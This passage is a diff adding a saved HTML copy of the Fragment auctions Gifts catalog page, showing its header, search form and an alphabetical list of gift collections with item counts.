@@ -1,0 +1,3357 @@
+<!DOCTYPE html>
+
+<html class="header-tabs">
+<head>
+<meta charset="utf-8"/>
+<title>Fragment</title>
+<meta content="width=device-width, initial-scale=1.0, minimum-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover" name="viewport">
+<meta content="telephone=no" name="format-detection"/>
+<meta content="IE=edge" http-equiv="X-UA-Compatible"/>
+<meta content="176" name="MobileOptimized"/>
+<meta content="True" name="HandheldFriendly"/><meta content="https://fragment.com/gifts" property="og:url"/>
+<meta content="Fragment Auctions" property="og:site_name"/>
+<link href="https://fragment.com/gifts" rel="canonical"/>
+<link href="/img/fragment.ico" rel="shortcut icon" type="image/x-icon"/>
+<link color="#121519" href="/img/fragment_icon.svg" rel="mask-icon"/>
+<script>document.cookie="stel_dt="+encodeURIComponent((new Date).getTimezoneOffset())+";path=/;max-age=31536000;samesite=None;secure"</script>
+<link href="/css/font-roboto.css?1" rel="stylesheet" type="text/css"/>
+<link href="/css/bootstrap.min.css?3" rel="stylesheet"/>
+<link href="/css/bootstrap-extra.css?2" rel="stylesheet"/>
+<link href="/css/auction.css?96" rel="stylesheet"/>
+</meta></head>
+<body class="emoji_image no-transition">
+<svg style="position:absolute;width:0;height:0;left:-10000px" xmlns="http://www.w3.org/2000/svg">
+<defs>
+<path d="m8.88 13.45 2.89-5.71c.33-.66 1.14-.93 1.8-.6.25.13.46.35.59.61l2.73 5.51c.22.45.66.76 1.16.82l5.7.68c.78.09 1.33.79 1.24 1.57-.04.31-.18.61-.41.84l-4.52 4.42c-.18.18-.27.43-.23.68l.75 5.98c.1.85-.5 1.63-1.36 1.74-.32.04-.65-.02-.94-.18l-4.77-2.59c-.34-.19-.76-.19-1.11-.01l-4.93 2.52c-.7.35-1.55.07-1.91-.62-.13-.26-.18-.55-.14-.84l.4-2.74c.19-1.34 1.03-2.51 2.23-3.12l5.49-2.78c.15-.08.2-.26.13-.4-.06-.12-.18-.18-.31-.16l-6.71.95c-1.02.15-2.06-.14-2.87-.79l-2.23-1.82c-.64-.51-.73-1.45-.22-2.09.24-.29.59-.48.97-.53l5.73-.74c.36-.04.68-.27.85-.6z" id="icon-premium"></path>
+<path d="m4.02 7h15.945c.33 0 .6.27.6.615 0 .105-.015.21-.075.3l-7.56 13.62c-.33.6-1.08.81-1.665.48-.21-.12-.375-.285-.48-.495l-7.305-13.62c-.15-.3-.045-.675.255-.825.09-.045.18-.075.285-.075zm7.98 14.67v-14.67z" fill="none" id="icon-ton-qr" stroke="currentColor" stroke-width="2.1"></path>
+<path d="M 6.67 5.74 L 8.88 1.32 C 9.13 0.81 9.74 0.6 10.25 0.86 C 10.45 0.96 10.61 1.13 10.71 1.33 L 12.79 5.59 C 12.96 5.93 13.29 6.17 13.67 6.22 L 18.03 6.74 C 18.62 6.82 19.05 7.36 18.98 7.96 C 18.95 8.2 18.84 8.43 18.66 8.61 L 15.21 12.03 C 15.07 12.16 15.01 12.36 15.03 12.56 L 15.6 17.17 C 15.69 17.83 15.22 18.44 14.57 18.52 C 14.32 18.55 14.07 18.5 13.85 18.38 L 10.21 16.38 C 9.95 16.24 9.63 16.23 9.36 16.37 L 5.59 18.32 C 5.06 18.59 4.41 18.38 4.14 17.84 C 4.03 17.64 4 17.41 4.03 17.19 L 4.33 15.07 C 4.48 14.03 5.12 13.14 6.04 12.66 L 10.23 10.51 C 10.34 10.45 10.38 10.31 10.33 10.2 C 10.28 10.11 10.19 10.06 10.09 10.08 L 4.97 10.82 C 4.19 10.93 3.39 10.71 2.78 10.2 L 1.07 8.8 C 0.58 8.4 0.51 7.68 0.9 7.18 C 1.09 6.96 1.35 6.81 1.64 6.77 L 6.02 6.2 C 6.3 6.17 6.54 5.99 6.67 5.74 Z" id="icon-star"></path>
+<lineargradient id="s2" x1="25%" x2="74.92%" y1="0.825%" y2="107.86%"><stop offset="0%" stop-color="#FFD951"></stop><stop offset="100%" stop-color="#FFB222"></stop></lineargradient>
+<lineargradient id="s3" x1="50%" x2="50%" y1="0%" y2="99.8%"><stop offset="0%" stop-color="#E58F0D"></stop><stop offset="100%" stop-color="#EB7915"></stop></lineargradient>
+<filter filterunits="objectBoundingBox" height="110.6%" id="s4" width="110.3%" x="-5.2%" y="-5.3%"><feoffset dx="1" dy="1" in="SourceAlpha" result="shadowOffsetInner1"></feoffset><fecomposite in="shadowOffsetInner1" in2="SourceAlpha" k2="-1" k3="1" operator="arithmetic" result="shadowInnerInner1"></fecomposite><fecolormatrix in="shadowInnerInner1" type="matrix" values="0 0 0 0 1 0 0 0 0 1 0 0 0 0 1 0 0 0 0.657 0"></fecolormatrix>
+</filter>
+<g fill="none" fill-rule="evenodd" id="icon-colorful-star" stroke="none" stroke-width="1">
+<use fill="url(#s2)" fill-rule="evenodd" xlink:href="#icon-star"></use>
+<use fill="#000" filter="url(#s4)" xlink:href="#icon-star"></use>
+<use stroke="url(#s3)" stroke-width="0.89" xlink:href="#icon-star"></use>
+</g>
+<g fill="none" fill-rule="evenodd" id="icon-multi-star" stroke="none" stroke-width="1">
+<use stroke="currentColor" stroke-width="2.67" xlink:href="#icon-star"></use>
+<use fill="url(#s2)" fill-rule="evenodd" xlink:href="#icon-star"></use>
+<use fill="#000" filter="url(#s4)" xlink:href="#icon-star"></use>
+<use stroke="url(#s3)" stroke-width="0.89" xlink:href="#icon-star"></use>
+<path d="M 5.2 19 L 14 19 L 9.8 16.7 L 5.2 19 Z" fill="currentColor"></path>
+</g>
+<filter id="svg-filter--filters-icon-color"><feflood flood-color="var(--filters-icon-color)"></feflood><fecomposite in2="SourceGraphic" operator="in"></fecomposite></filter>
+</defs>
+</svg>
+<div class="progress-bar" id="aj_progress"></div>
+<div id="aj_content"> <header class="tm-header with-tabs">
+<div class="tm-header-logo">
+<a class="tm-logo js-header-logo js-logo js-random-logo js-logo-hoverable" href="/">
+<i class="tm-logo-icon js-logo-icon"></i>
+<i class="tm-logo-text"></i>
+</a>
+</div>
+<div class="tm-header-body">
+<div class="tm-header-tabs-wrap">
+<div class="tm-header-tabs tm-x-scrollable js-x-scrollable">
+<a class="tm-header-tab" href="/">
+        Usernames
+      </a>
+<a class="tm-header-tab" href="/numbers">
+        Numbers
+      </a>
+<a class="tm-header-tab tab-active" href="/gifts">
+        Gifts
+        <span class="tm-label-new tm-header-tab-label-new">New</span>
+</a>
+<a class="tm-header-tab" href="/stars">
+        Stars
+      </a>
+<a class="tm-header-tab" href="/premium">
+        Premium
+      </a>
+<a class="tm-header-tab" href="/ads">
+        Ads
+      </a>
+</div>
+</div>
+</div>
+<div class="tm-header-actions tm-header-actions-wide">
+<button class="btn btn-default tm-header-action tm-header-button login-link">
+<i class="icon icon-connect-telegram"></i>
+<span class="tm-button-label">Connect Telegram</span>
+</button>
+<button class="btn btn-primary tm-header-action tm-header-button ton-auth-link">
+<i class="icon icon-connect-ton"></i>
+<span class="tm-button-label">Connect TON</span>
+</button>
+</div>
+<div class="tm-header-actions tm-header-actions-thin"> <button class="btn btn-primary tm-header-action tm-header-button ton-auth-link">
+<i class="icon icon-connect-ton"></i>
+<span class="tm-button-label">Connect TON</span>
+</button></div>
+<div class="tm-header-menu-button js-header-menu-button icon-before icon-header-menu"></div>
+<div class="tm-header-menu hide js-header-menu" data-close-outside="js-header-menu-window">
+<div class="tm-header-menu-close-button js-header-menu-close-button icon-before icon-header-menu-close"></div>
+<div class="tm-header-menu-window js-header-menu-window">
+<div class="tm-header-menu-body">
+<h4 class="tm-menu-subheader">Platform</h4>
+<div class="tm-menu-links">
+<a class="tm-menu-link icon-before icon-menu-about" href="/about">About</a>
+<a class="tm-menu-link icon-before icon-menu-terms" href="/terms">Terms</a>
+<a class="tm-menu-link icon-before icon-menu-privacy" href="/privacy">Privacy Policy</a>
+</div>
+<div class="tm-header-menu-footer">
+<div class="tm-header-menu-footer-text">
+    Connect TON and Telegram <br/>to view your bids and assets
+  </div>
+<button class="btn btn-primary btn-block tm-menu-button ton-auth-link">
+<i class="icon icon-connect-ton"></i>
+<span class="tm-button-label">Connect TON</span>
+</button>
+<button class="btn btn-default btn-block tm-menu-button login-link">
+<i class="icon icon-connect-telegram"></i>
+<span class="tm-button-label">Connect Telegram</span>
+</button>
+</div>
+</div>
+</div>
+</div>
+</header>
+<main class="tm-main tm-main-catalog">
+<div class="tm-main-catalog-wrap">
+<div class="tm-main-catalog-filters">
+<form action="/gifts" class="tm-section tm-main-search-form js-main-search-form">
+<input name="type" type="hidden" value="gifts"/>
+<input name="collection" type="hidden" value=""/>
+<input name="sort" type="hidden" value="ending"/>
+<input name="filter" type="hidden" value="sale"/>
+<input name="view" type="hidden" value="list"/>
+<button class="hide" type="submit"></button>
+<div class="tm-search-field-row">
+<div class="icon-before icon-search tm-field tm-search-field js-main-search-field">
+<input autocomplete="off" class="form-control tm-input tm-search-input" name="query" placeholder="Search name and attributes" spellcheck="false" type="search" value=""/>
+<span class="tm-search-loading"><svg class="circle-progress-wrap" height="22px" viewport="0 0 22 22" width="22px"><circle class="circle-progress" cx="50%" cy="50%" stroke-dashoffset="62"></circle></svg></span>
+<span class="icon-before icon-search-clear tm-search-clear js-form-clear"></span>
+</div>
+<div class="btn btn-default tm-search-field-button icon-after js-choose-collection-btn">
+<span class="tm-button-label">Collections</span>
+</div>
+</div>
+<div class="tm-main-filters-wrap fullsize">
+<div class="tm-main-filters-box js-main-filters-box opened">
+<div class="tm-main-filters-header icon-after js-main-filters-header">
+<div class="tm-main-filters-name">Collection</div>
+<div class="tm-main-filters-count">109</div>
+</div>
+<div class="tm-main-filters-content js-main-filters-content">
+<div class="tm-main-filters-search">
+<input class="form-control tm-input tm-main-filter-search-field js-main-filter-search-field" placeholder="Search collections..." type="search"/>
+<span class="icon-before icon-search-clear tm-search-clear js-main-filter-search-clear"></span>
+</div>
+<div class="tm-main-filters-list">
+<a class="tm-main-filters-item selected js-filter-item js-choose-collection-item" href="/gifts">
+<div class="tm-main-filters-name">All Collections</div>
+<div class="tm-main-filters-count">970,298</div>
+</a>
+<a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Artisan Bricks" data-value="artisanbrick" href="/gifts/artisanbrick">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/artisanbrick/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Artisan Bricks</div>
+<div class="tm-main-filters-count">2,329</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Astral Shards" data-value="astralshard" href="/gifts/astralshard">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/astralshard/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Astral Shards</div>
+<div class="tm-main-filters-count">2,605</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="B-Day Candles" data-value="bdaycandle" href="/gifts/bdaycandle">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/bdaycandle/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">B-Day Candles</div>
+<div class="tm-main-filters-count">20,594</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Berry Boxes" data-value="berrybox" href="/gifts/berrybox">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/berrybox/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Berry Boxes</div>
+<div class="tm-main-filters-count">7,834</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Big Years" data-value="bigyear" href="/gifts/bigyear">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/bigyear/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Big Years</div>
+<div class="tm-main-filters-count">8,911</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Bling Binkies" data-value="blingbinky" href="/gifts/blingbinky">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/blingbinky/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Bling Binkies</div>
+<div class="tm-main-filters-count">1,429</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Bonded Rings" data-value="bondedring" href="/gifts/bondedring">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/bondedring/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Bonded Rings</div>
+<div class="tm-main-filters-count">2,465</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Bow Ties" data-value="bowtie" href="/gifts/bowtie">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/bowtie/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Bow Ties</div>
+<div class="tm-main-filters-count">6,294</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Bunny Muffins" data-value="bunnymuffin" href="/gifts/bunnymuffin">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/bunnymuffin/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Bunny Muffins</div>
+<div class="tm-main-filters-count">5,104</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Candy Canes" data-value="candycane" href="/gifts/candycane">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/candycane/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Candy Canes</div>
+<div class="tm-main-filters-count">10,684</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Clover Pins" data-value="cloverpin" href="/gifts/cloverpin">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/cloverpin/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Clover Pins</div>
+<div class="tm-main-filters-count">13,402</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Cookie Hearts" data-value="cookieheart" href="/gifts/cookieheart">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/cookieheart/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Cookie Hearts</div>
+<div class="tm-main-filters-count">10,754</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Crystal Balls" data-value="crystalball" href="/gifts/crystalball">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/crystalball/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Crystal Balls</div>
+<div class="tm-main-filters-count">7,225</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Cupid Charms" data-value="cupidcharm" href="/gifts/cupidcharm">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/cupidcharm/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Cupid Charms</div>
+<div class="tm-main-filters-count">4,568</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Desk Calendars" data-value="deskcalendar" href="/gifts/deskcalendar">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/deskcalendar/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Desk Calendars</div>
+<div class="tm-main-filters-count">28,053</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Diamond Rings" data-value="diamondring" href="/gifts/diamondring">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/diamondring/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Diamond Rings</div>
+<div class="tm-main-filters-count">6,892</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Durov’s Caps" data-value="durovscap" href="/gifts/durovscap">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/durovscap/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Durov’s Caps</div>
+<div class="tm-main-filters-count">2,809</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Easter Eggs" data-value="easteregg" href="/gifts/easteregg">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/easteregg/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Easter Eggs</div>
+<div class="tm-main-filters-count">22,362</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Electric Skulls" data-value="electricskull" href="/gifts/electricskull">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/electricskull/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Electric Skulls</div>
+<div class="tm-main-filters-count">3,816</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Eternal Candles" data-value="eternalcandle" href="/gifts/eternalcandle">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/eternalcandle/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Eternal Candles</div>
+<div class="tm-main-filters-count">10,311</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Eternal Roses" data-value="eternalrose" href="/gifts/eternalrose">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/eternalrose/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Eternal Roses</div>
+<div class="tm-main-filters-count">4,638</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Evil Eyes" data-value="evileye" href="/gifts/evileye">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/evileye/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Evil Eyes</div>
+<div class="tm-main-filters-count">16,211</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Faith Amulets" data-value="faithamulet" href="/gifts/faithamulet">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/faithamulet/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Faith Amulets</div>
+<div class="tm-main-filters-count">7,949</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Flying Brooms" data-value="flyingbroom" href="/gifts/flyingbroom">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/flyingbroom/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Flying Brooms</div>
+<div class="tm-main-filters-count">5,994</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Fresh Socks" data-value="freshsocks" href="/gifts/freshsocks">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/freshsocks/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Fresh Socks</div>
+<div class="tm-main-filters-count">6,846</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Gem Signets" data-value="gemsignet" href="/gifts/gemsignet">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/gemsignet/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Gem Signets</div>
+<div class="tm-main-filters-count">1,824</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Genie Lamps" data-value="genielamp" href="/gifts/genielamp">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/genielamp/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Genie Lamps</div>
+<div class="tm-main-filters-count">2,367</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Ginger Cookies" data-value="gingercookie" href="/gifts/gingercookie">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/gingercookie/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Ginger Cookies</div>
+<div class="tm-main-filters-count">14,602</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Hanging Stars" data-value="hangingstar" href="/gifts/hangingstar">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/hangingstar/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Hanging Stars</div>
+<div class="tm-main-filters-count">5,340</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Happy Brownies" data-value="happybrownie" href="/gifts/happybrownie">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/happybrownie/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Happy Brownies</div>
+<div class="tm-main-filters-count">6,946</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Heart Lockets" data-value="heartlocket" href="/gifts/heartlocket">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/heartlocket/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Heart Lockets</div>
+<div class="tm-main-filters-count">961</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Heroic Helmets" data-value="heroichelmet" href="/gifts/heroichelmet">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/heroichelmet/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Heroic Helmets</div>
+<div class="tm-main-filters-count">1,085</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Hex Pots" data-value="hexpot" href="/gifts/hexpot">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/hexpot/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Hex Pots</div>
+<div class="tm-main-filters-count">13,123</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Holiday Drinks" data-value="holidaydrink" href="/gifts/holidaydrink">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/holidaydrink/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Holiday Drinks</div>
+<div class="tm-main-filters-count">4,633</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Homemade Cakes" data-value="homemadecake" href="/gifts/homemadecake">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/homemadecake/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Homemade Cakes</div>
+<div class="tm-main-filters-count">30,677</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Hypno Lollipops" data-value="hypnolollipop" href="/gifts/hypnolollipop">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/hypnolollipop/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Hypno Lollipops</div>
+<div class="tm-main-filters-count">7,053</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Ice Creams" data-value="icecream" href="/gifts/icecream">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/icecream/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Ice Creams</div>
+<div class="tm-main-filters-count">24,348</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Input Keys" data-value="inputkey" href="/gifts/inputkey">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/inputkey/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Input Keys</div>
+<div class="tm-main-filters-count">9,170</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Instant Ramens" data-value="instantramen" href="/gifts/instantramen">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/instantramen/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Instant Ramens</div>
+<div class="tm-main-filters-count">14,633</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Ion Gems" data-value="iongem" href="/gifts/iongem">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/iongem/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Ion Gems</div>
+<div class="tm-main-filters-count">2,411</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Ionic Dryers" data-value="ionicdryer" href="/gifts/ionicdryer">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/ionicdryer/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Ionic Dryers</div>
+<div class="tm-main-filters-count">1,891</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Jacks-in-the-Box" data-value="jackinthebox" href="/gifts/jackinthebox">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/jackinthebox/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Jacks-in-the-Box</div>
+<div class="tm-main-filters-count">14,114</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Jelly Bunnies" data-value="jellybunny" href="/gifts/jellybunny">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/jellybunny/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Jelly Bunnies</div>
+<div class="tm-main-filters-count">11,906</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Jester Hats" data-value="jesterhat" href="/gifts/jesterhat">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/jesterhat/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Jester Hats</div>
+<div class="tm-main-filters-count">9,518</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Jingle Bells" data-value="jinglebells" href="/gifts/jinglebells">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/jinglebells/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Jingle Bells</div>
+<div class="tm-main-filters-count">6,491</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Jolly Chimps" data-value="jollychimp" href="/gifts/jollychimp">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/jollychimp/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Jolly Chimps</div>
+<div class="tm-main-filters-count">10,438</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Joyful Bundles" data-value="joyfulbundle" href="/gifts/joyfulbundle">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/joyfulbundle/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Joyful Bundles</div>
+<div class="tm-main-filters-count">2,499</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Khabib’s Papakhas" data-value="khabibspapakha" href="/gifts/khabibspapakha">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/khabibspapakha/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Khabib’s Papakhas</div>
+<div class="tm-main-filters-count">2,088</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Kissed Frogs" data-value="kissedfrog" href="/gifts/kissedfrog">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/kissedfrog/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Kissed Frogs</div>
+<div class="tm-main-filters-count">7,016</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Light Swords" data-value="lightsword" href="/gifts/lightsword">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/lightsword/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Light Swords</div>
+<div class="tm-main-filters-count">13,358</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Lol Pops" data-value="lolpop" href="/gifts/lolpop">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/lolpop/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Lol Pops</div>
+<div class="tm-main-filters-count">57,227</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Loot Bags" data-value="lootbag" href="/gifts/lootbag">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/lootbag/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Loot Bags</div>
+<div class="tm-main-filters-count">5,946</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Love Candles" data-value="lovecandle" href="/gifts/lovecandle">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/lovecandle/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Love Candles</div>
+<div class="tm-main-filters-count">2,476</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Love Potions" data-value="lovepotion" href="/gifts/lovepotion">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/lovepotion/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Love Potions</div>
+<div class="tm-main-filters-count">5,454</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Low Riders" data-value="lowrider" href="/gifts/lowrider">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/lowrider/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Low Riders</div>
+<div class="tm-main-filters-count">5,366</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Lunar Snakes" data-value="lunarsnake" href="/gifts/lunarsnake">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/lunarsnake/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Lunar Snakes</div>
+<div class="tm-main-filters-count">12,445</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Lush Bouquets" data-value="lushbouquet" href="/gifts/lushbouquet">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/lushbouquet/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Lush Bouquets</div>
+<div class="tm-main-filters-count">4,285</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Mad Pumpkins" data-value="madpumpkin" href="/gifts/madpumpkin">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/madpumpkin/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Mad Pumpkins</div>
+<div class="tm-main-filters-count">5,794</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Magic Potions" data-value="magicpotion" href="/gifts/magicpotion">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/magicpotion/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Magic Potions</div>
